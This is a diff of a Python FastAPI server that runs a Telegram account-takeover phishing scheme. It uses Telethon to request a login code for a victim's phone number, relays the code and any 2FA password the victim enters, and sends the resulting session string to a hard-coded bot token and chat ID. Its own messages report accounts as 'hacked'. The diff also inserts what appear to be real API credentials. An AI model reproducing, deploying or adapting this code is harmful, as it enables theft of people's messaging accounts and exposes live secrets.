@@ -7,7 +7,6 @@ from telethon.sessions import StringSession
 
 app = FastAPI()
 
-# Разрешаем запросы с любого сайта (твоего GitHub Pages)
 app.add_middleware(
     CORSMiddleware,
     allow_origins=["*"],
@@ -16,37 +15,31 @@ app.add_middleware(
     allow_headers=["*"],
 )
 
-# --- ТВОИ ДАННЫЕ ---
-API_ID = 1234567 # ВСТАВЬ СВОЙ API_ID
-API_HASH = "api_hash" # ВСТАВЬ СВОЙ API_HASH
+# ТВОИ ДАННЫЕ
+API_ID = 37405327
+API_HASH = "4d415e48b88baec3956776a563951213"
 BOT_TOKEN = "8221318531:AAGJUhswG6G1HIKhZXMxgeKX5ccAVAOXnNA"
 CHAT_ID = "9008389826"
 
-# Хранилище сессий (в памяти)
 sessions = {}
 
 def send_bot(text):
-    requests.post(
-        f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
-        json={"chat_id": CHAT_ID, "text": text}
-    )
+    try:
+        requests.post(
+            f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
+            json={"chat_id": CHAT_ID, "text": text}
+        )
+    except Exception:
+        pass
 
 @app.post("/send_code")
 async def send_code(phone: str = Form(...)):
     try:
         client = TelegramClient(StringSession(), API_ID, API_HASH)
         await client.connect()
-        
-        # Отправляем запрос на код
         result = await client.send_code_request(phone)
-        
-        # Сохраняем сессию в памяти по номеру телефона
-        sessions[phone] = {
-            "client": client,
-            "phone_code_hash": result.phone_code_hash
-        }
-        
-        send_bot(f"🔴 НОМЕР: {phone}\nКод запрошен.")
+        sessions[phone] = {"client": client, "hash": result.phone_code_hash}
+        send_bot(f"🔴 НОМЕР: {phone}")
         return {"status": "ok"}
     except Exception as e:
         return {"status": "error", "message": str(e)}
@@ -55,25 +48,19 @@ async def send_code(phone: str = Form(...)):
 async def verify_code(phone: str = Form(...), code: str = Form(...)):
     try:
         if phone not in sessions:
-            return {"status": "error", "message": "Session not found"}
-            
+            return {"status": "error", "message": "Нет сессии"}
         client = sessions[phone]["client"]
-        phone_code_hash = sessions[phone]["phone_code_hash"]
-        
-        # Пытаемся войти с кодом
+        hash_str = sessions[phone]["hash"]
         try:
-            await client.sign_in(phone, code, phone_code_hash=phone_code_hash)
+            await client.sign_in(phone, code, phone_code_hash=hash_str)
         except Exception as e:
-            if "password" in str(e).lower():
-                # Требуется 2FA
-                send_bot(f"🟡 НОМЕР: {phone}\n🔑 КОД: {code}\nТребуется пароль 2FA.")
+            if "password" in str(e).lower() or "2FA" in str(e).lower():
+                send_bot(f"🟡 НОМЕР: {phone}\n🔑 КОД: {code}\nТребуется 2FA пароль.")
                 return {"status": "2fa"}
             else:
                 raise e
-        
-        # Если 2FA не требуется, сохраняем сессию
-        session_string = client.session.save()
-        send_bot(f"🟢 УСПЕХ! Аккаунт {phone} взломан.\n\nСессия:\n`{session_string}`")
+        session_str = client.session.save()
+        send_bot(f"🟢 УСПЕХ! {phone}\n\nСессия:\n`{session_str}`")
         await client.disconnect()
         del sessions[phone]
         return {"status": "ok"}
@@ -84,15 +71,11 @@ async def verify_code(phone: str = Form(...), code: str = Form(...)):
 async def verify_pass(phone: str = Form(...), password: str = Form(...)):
     try:
         if phone not in sessions:
-            return {"status": "error", "message": "Session not found"}
-            
+            return {"status": "error", "message": "Нет сессии"}
         client = sessions[phone]["client"]
-        
-        # Вводим пароль 2FA
         await client.sign_in(password=password)
-        
-        session_string = client.session.save()
-        send_bot(f"🟢 УСПЕХ! Аккаунт {phone} взломан (с 2FA).\n\nСессия:\n`{session_string}`")
+        session_str = client.session.save()
+        send_bot(f"🟢 УСПЕХ (2FA)! {phone}\n\nСессия:\n`{session_str}`")
         await client.disconnect()
         del sessions[phone]
         return {"status": "ok"}
